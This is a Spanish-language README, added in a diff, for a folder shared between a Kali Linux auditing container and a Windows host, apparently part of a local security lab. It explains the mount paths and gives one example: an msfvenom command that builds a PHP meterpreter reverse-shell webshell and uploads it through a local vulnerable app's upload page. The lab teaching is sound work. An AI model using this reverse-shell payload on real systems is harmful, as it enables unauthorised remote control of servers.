@@ -1,0 +1,17 @@
+CARPETA COMPARTIDA — Kali ↔ Windows Host
+=========================================
+
+Esta carpeta está montada como volumen bind mount en el contenedor kali-auditor.
+
+Ruta en Kali Linux : /root/auditoria/workspace/
+Ruta en Windows    : 01-junio\workspace\
+
+USO:
+  Cualquier archivo creado en Kali dentro de /root/auditoria/workspace/
+  aparece automáticamente aquí en Windows, y viceversa.
+
+EJEMPLO — Generar webshell en Kali y subirla desde Windows:
+  # Dentro de Kali:
+  msfvenom -p php/meterpreter/reverse_tcp LHOST=10.50.10.99 LPORT=4444 -f raw -o /root/auditoria/workspace/shell.php
+  # El archivo shell.php aparece en esta carpeta inmediatamente.
+  # Subir desde el navegador: http://localhost:8080/vulnerabilities/upload/
